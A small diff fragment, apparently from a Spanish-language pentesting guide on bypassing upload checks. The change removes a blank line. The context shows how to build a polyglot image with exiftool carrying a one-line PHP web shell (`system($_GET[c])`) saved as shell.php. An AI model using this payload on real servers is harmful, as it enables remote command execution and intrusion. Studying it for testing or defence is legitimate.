@@ -60,7 +60,6 @@ Cuando validan los primeros bytes del contenido:
 
 
 ## Polyglot — imagen válida + código
-
 Un archivo que **es** una imagen válida Y contiene PHP: pasa la validación de contenido (se abre como imagen) y ejecuta si se incluye/procesa como PHP. Se arma con `exiftool` metiendo el payload en un campo de comentario:
 ```sh
 exiftool -Comment='<?php system($_GET[c]); ?>' foto.jpg -o shell.php
